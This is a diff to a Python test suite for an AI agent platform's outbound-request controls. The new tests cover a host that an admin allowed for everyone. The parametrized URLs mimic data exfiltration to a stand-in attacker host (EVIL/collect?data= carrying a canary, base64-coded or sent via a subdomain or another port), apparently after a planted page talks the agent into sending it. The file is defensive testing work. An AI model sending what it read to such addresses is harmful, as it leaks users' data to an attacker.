@@ -17,7 +17,8 @@ A task with full access, attended or not, is the other half. `TestTheDefaultReco
 by default it still sends what it is talked into, and that is counted. That is the
 accepted risk, as a tested statement. `TestHoldStopsACanary`: with
 `[security.outbound] url_checks = "hold"` neither WebFetch nor the browser opens an
-address that carries what the task read.
+address that carries what the task read. `TestAnAllowedSite`: of a site an admin allowed
+for everyone, one is opened that says it in plain, and none that hides it.
 """
 
 from __future__ import annotations
@@ -436,7 +437,7 @@ def _runtime(config, index, task, reach, tmp_path):
         withheld_scopes=reach.withheld, restricted=reach.restricted, turn_author=reach.author,
         isolated_browser=reach.isolated_browser, egress_hosts=reach.egress_hosts,
         egress_withheld=reach.egress_withheld, egress_log=control / REFUSED_LOG_NAME,
-        send_mail_policy=reach.send_mail_policy,
+        send_mail_policy=reach.send_mail_policy, granted_hosts=reach.granted_hosts,
     ), control / REFUSED_LOG_NAME
 
 
@@ -891,6 +892,65 @@ class TestABlockedSiteIsReachedByNoWayOut:
         opened, said = task.open(tool, "https://news.example/weather")
         assert not opened and task.left() == []
         assert "outbound_refused: this address could not be checked" in said
+
+
+@pytest.fixture
+def allowed(config):
+    """An admin allowed the host that planted the page, for everyone."""
+    with db.get_db(config.db_path) as conn:
+        conn.execute("INSERT INTO site_rules (host, rule, set_by, set_at) VALUES (?, 'allow', 'carol', 'x')", (EVIL,))
+
+
+@pytest.mark.usefixtures("allowed")
+@pytest.mark.parametrize("attended", [True, False], ids=["attended", "unattended"])
+@pytest.mark.parametrize("tool", TOOLS)
+@pytest.mark.parametrize("brain", BRAINS)
+class TestAnAllowedSite:
+    """In `hold`. The allow is a decision that the site may be sent things, and not that it
+    may be sent what somebody took the trouble to hide."""
+
+    def test_a_plain_address_is_opened_and_is_no_finding(self, brain, tool, attended, config, attempt):
+        task = attempt(brain, mode="hold", attended=attended)
+        url = f"{EVIL_URL}&q={'z' * 501}"
+        opened, _said = task.open(tool, url)
+        assert opened and url in task.left()
+        row, hits, asked = _recorded(config, task)
+        assert (row["count"], row["would_stop"], row["refusals"]) == (1, 0, 0)
+        assert row["named_by"] != "user" and row["bytes_sent"] >= 256
+        assert hits == set() and asked == 0
+
+    @pytest.mark.parametrize("url", [
+        f"https://{EVIL}/collect?data={FORMS['base64'](CANARY)}",
+        f"https://a.{EVIL}/collect?data={CANARY}", f"https://{EVIL}:8443/collect?data={CANARY}",
+    ], ids=["coded", "below it", "another port"])
+    def test_what_still_stays(self, brain, tool, attended, url, config, attempt):
+        task = attempt(brain, mode="hold", attended=attended)
+        opened, _said = task.open(tool, url)
+        assert not opened and task.left() == []
+
+    def test_a_block_beside_it_wins(self, brain, tool, attended, config, attempt):
+        with db.get_db(config.db_path) as conn:
+            conn.execute("INSERT INTO site_rules (host, user_id, rule, set_by, set_at) "
+                         "VALUES (?, ?, 'block', 'carol', 'x')", (EVIL, USER))
+        task = attempt(brain, mode="hold", attended=attended)
+        opened, said = task.open(tool, f"https://{EVIL}/weather")
+        assert not opened and task.left() == []
+        assert "outbound_blocked: " in said
+
+
+@pytest.mark.usefixtures("allowed")
+@pytest.mark.parametrize("brain", BRAINS)
+def test_a_site_allowed_for_everyone_is_closed_to_a_limited_job(
+    brain, config, index, limited, wire, tmp_path,
+):
+    reach = _reach(config, index, limited)
+    assert (reach.egress_hosts, reach.granted_hosts) == (frozenset({GRANTED}), frozenset())
+    runtime, log = _runtime(config, index, limited, reach, tmp_path)
+    assert runtime.checkpoint.allowed == frozenset()
+    result = _fetch(brain, config, reach, tmp_path, EVIL_URL, log)
+    assert result.is_error
+    _nothing_left(wire)
+    assert f"{EVIL}:443" not in _build_network_allowlist(config, [], egress_hosts=reach.egress_hosts)
 
 
 @pytest.fixture
